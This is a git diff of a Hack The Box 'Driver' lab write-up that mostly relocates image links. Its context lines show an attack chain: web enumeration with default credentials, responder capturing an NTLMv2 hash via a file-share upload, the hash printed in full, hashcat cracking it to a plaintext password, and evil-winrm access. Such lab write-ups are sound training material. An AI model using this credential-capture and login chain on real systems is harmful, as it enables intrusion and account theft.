@@ -15,7 +15,7 @@ publish: false
 
 ## Driver HTB Machine
 
-![150](../../../../.gitbook/assets/Driver.png)
+![150](attachments/Driver.png)
 
 > \[!summary] TL;DR vuln → foothold → privesc (one line)
 
@@ -96,13 +96,13 @@ Nmap done: 1 IP address (1 host up) scanned in 49.29 seconds
 
 ### Web : Microsoft IIS httpd 10.0
 
-![](../../../../.gitbook/assets/Driver-1.png)
+![](attachments/Driver-1.png)
 
-![](../../../../.gitbook/assets/Driver-2.png)
+![](attachments/Driver-2.png)
 
 login creds - admin:admin
 
-![](../../../../.gitbook/assets/Driver-3.png)
+![](attachments/Driver-3.png)
 
 `fw_up.php` for Firmware Updates Header `index.php` for the rest of the headers
 
@@ -110,7 +110,7 @@ login creds - admin:admin
 gobuster dir -U admin -P admin -u http://10.129.2.171:80 -w /usr/share/seclists/Discovery/Web-Content/raft-medium-words.txt
 ```
 
-![](../../../../.gitbook/assets/Driver-4.png)
+![](attachments/Driver-4.png)
 
 > Select printer model and upload the respective firmware update to our file share.
 
@@ -149,17 +149,17 @@ using responder
 sudo responder -I tun0
 ```
 
-![428](../../../../.gitbook/assets/Driver-5.png)
+![428](attachments/Driver-5.png)
 
 Make sure smb server is `ON`
 
 ### Upload to payload and submit
 
-![](../../../../.gitbook/assets/Driver-7.png)
+![](attachments/Driver-7.png)
 
 ### Capture
 
-![](../../../../.gitbook/assets/Driver-6.png)
+![](attachments/Driver-6.png)
 
 ```
 tony::DRIVER:73c9b34edfc9c6b5:D70A3525BF441EB5666C14E3F7609615:010100000000000000FE5729498FDD0173BF74CBFF8318350000000002000800590041005100430001001E00570049004E002D0044003600390031004900480052004200310037005A0004003400570049004E002D0044003600390031004900480052004200310037005A002E0059004100510043002E004C004F00430041004C000300140059004100510043002E004C004F00430041004C000500140059004100510043002E004C004F00430041004C000700080000FE5729498FDD010600040002000000080030003000000000000000000000000020000046A01C812B5ED687180DFB9E214478B3110D0045FA61F0092C643D02A00F5D8D0A001000000000000000000000000000000000000900200063006900660073002F00310030002E00310030002E00310034002E0039003600000000000000000000000000
@@ -175,9 +175,9 @@ hashcat -m 5600 loot/tony.hash  /usr/share/wordlists/rockyou.txt
 hashcat loot/tony.hash --show
 ```
 
-![](../../../../.gitbook/assets/Driver-8.png)
+![](attachments/Driver-8.png)
 
-![926](../../../../.gitbook/assets/Driver-9.png)
+![926](attachments/Driver-9.png)
 
 tony:liltony
 
@@ -188,7 +188,7 @@ nxc winrm 10.129.2.171 -u tony -p liltony
 evil-winrm -i $TARGET -u tony -p liltony
 ```
 
-![](<../../../../.gitbook/assets/Pasted image 20261219000354.png>)
+![](<attachments/Pasted image 20261219000354.png>)
 
 ### User flag
 
@@ -197,7 +197,7 @@ Get-ChildItem -Path C:\Users\tony -Recurse -Filter "user.txt" -File
 type C:\Users\tony\Desktop\user.txt
 ```
 
-![](../../../../.gitbook/assets/Driver-10.png)
+![](attachments/Driver-10.png)
 
 ***
 
